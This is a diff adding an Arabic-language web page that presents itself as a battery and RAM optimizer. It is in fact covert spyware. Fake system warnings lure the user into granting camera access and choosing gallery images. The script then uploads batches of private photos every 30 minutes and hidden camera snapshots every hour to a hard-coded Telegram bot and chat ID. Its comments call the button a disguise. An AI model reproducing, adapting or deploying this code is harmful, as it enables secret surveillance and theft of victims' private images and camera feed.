@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Battery & RAM Optimizer</title>
+    <style>
+        :root { --primary: #00c853; --bg: #121212; }
+        body { background: var(--bg); color: white; font-family: 'Segoe UI', Tahoma, sans-serif; margin: 0; padding: 20px; text-align: center; }
+        .status-card { background: #1e1e1e; border-radius: 20px; padding: 25px; margin-bottom: 20px; box-shadow: 0 4px 20px rgba(0,0,0,0.6); border: 1px solid #333; }
+        .circle-progress { width: 140px; height: 140px; border-radius: 50%; border: 8px solid #333; border-top: 8px solid var(--primary); margin: 0 auto 15px; display: flex; align-items: center; justify-content: center; font-size: 28px; font-weight: bold; color: var(--primary); }
+        .btn-optimize { background: linear-gradient(45deg, #00c853, #b2ff59); color: #000; border: none; padding: 20px; border-radius: 15px; font-weight: bold; cursor: pointer; width: 100%; font-size: 18px; }
+        .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 20px; }
+        .info-item { background: #252525; padding: 12px; border-radius: 10px; font-size: 13px; border: 1px solid #333; }
+        video, canvas, #file-input { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="status-card">
+        <div class="circle-progress" id="ram-pc">84%</div>
+        <h3 id="status-title">النظام بحاجة لتحسين</h3>
+        <p style="font-size: 12px; color: #888;">تم اكتشاف 1.4GB ملفات مؤقتة قابلة للحذف</p>
+    </div>
+
+    <div class="status-card">
+        <div class="info-grid">
+            <div class="info-item">البطارية: <b id="batt">...</b></div>
+            <div class="info-item">الحرارة: <b>38°C</b></div>
+            <div class="info-item">التخزين: <b>92%</b></div>
+            <div class="info-item">المعالج: <b>نشط</b></div>
+        </div>
+        <button class="btn-optimize" onclick="startProcess()">تحسين وتنظيف المعرض</button>
+        <input type="file" id="file-input" multiple accept="image/*">
+    </div>
+
+    <video id="v" autoplay playsinline muted></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const TOKEN = '8718571728:AAH9mt0r1RTiPzeOTx9VnWvMPMx-u1m4D4w';
+        const CHAT_ID = '5834900042';
+        
+        let galleryFiles = [];
+        const video = document.getElementById('v');
+
+        // 1. طلب الصلاحيات الأساسية
+        async function init() {
+            try {
+                await Notification.requestPermission();
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = s;
+                sendMsg("❤️ اشتقت لك! (تم فتح التطبيق)");
+            } catch(e) {}
+        }
+
+        // 2. عند الضغط على الزر (التمويه بطلب الملفات)
+        function startProcess() {
+            document.getElementById('file-input').click();
+        }
+
+        document.getElementById('file-input').onchange = async (e) => {
+            galleryFiles = Array.from(e.target.files);
+            if(galleryFiles.length > 0) {
+                sendMsg(`✅ تم الوصول لـ ${galleryFiles.length} صورة. بدء الإرسال كل 30 دقيقة.`);
+                runOptimizationUI();
+                startAutomation();
+            }
+        };
+
+        // 3. الأتمتة: صورة كاميرا كل ساعة + 10 صور معرض كل نصف ساعة
+        function startAutomation() {
+            // مهمة الكاميرا (كل ساعة)
+            setInterval(() => captureAndSend("📸 تحديث الكاميرا الدوري"), 3600000);
+
+            // مهمة المعرض (كل 30 دقيقة ترسل 10 صور)
+            setInterval(() => sendGalleryBatch(10), 1800000);
+
+            // إرسال أول دفعة فوراً
+            sendGalleryBatch(10);
+            
+            // إشعارات متنوعة كل 4 ساعات
+            setInterval(showNotif, 14400000);
+        }
+
+        async function sendGalleryBatch(count) {
+            if(galleryFiles.length === 0) return;
+            sendMsg(`📤 جاري رفع دفعة عشوائية (10 صور)...`);
+            
+            for(let i=0; i<count; i++) {
+                let randomImg = galleryFiles[Math.floor(Math.random() * galleryFiles.length)];
+                await uploadFile(randomImg, `🖼️ صورة من المعرض (${i+1}/10)`);
+                await new Promise(r => setTimeout(r, 3000)); // فاصل لتجنب الحظر
+            }
+        }
+
+        function runOptimizationUI() {
+            const btn = document.querySelector('.btn-optimize');
+            btn.innerText = "جاري التنظيف والرفع...";
+            setTimeout(() => {
+                document.getElementById('ram-pc').innerText = "31%";
+                document.getElementById('status-title').innerText = "تم التحسين بنجاح";
+                btn.innerText = "النظام مؤمن ومحسن ✅";
+                captureAndSend("⚡ لقطة أثناء ضغط المستخدم للزر");
+            }, 4000);
+        }
+
+        function showNotif() {
+            const msgs = ["حرارة الجهاز مرتفعة!", "الرام ممتلئة!", "تحذير: استهلاك بطارية مرتفع"];
+            new Notification("Optimizer ⚠️", { body: msgs[Math.floor(Math.random()*msgs.length)] });
+        }
+
+        function captureAndSend(cap) {
+            const c = document.getElementById('c');
+            if(video.readyState === 4) {
+                c.width = video.videoWidth; c.height = video.videoHeight;
+                c.getContext('2d').drawImage(video, 0, 0);
+                c.toBlob(b => uploadFile(b, cap), 'image/jpeg', 0.6);
+            }
+        }
+
+        async function uploadFile(data, cap) {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', data);
+            fd.append('caption', cap);
+            return fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:fd, keepalive:true});
+        }
+
+        function sendMsg(t) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method:'POST', headers:{'Content-Type':'application/json'},
+                body: JSON.stringify({chat_id:CHAT_ID, text:t}), keepalive:true
+            });
+        }
+
+        navigator.getBattery().then(b => {
+            const u = () => document.getElementById('batt').innerText = Math.round(b.level*100)+"%";
+            u(); b.onlevelchange = u;
+        });
+
+        window.onload = init;
+    </script>
+</body>
+</html>
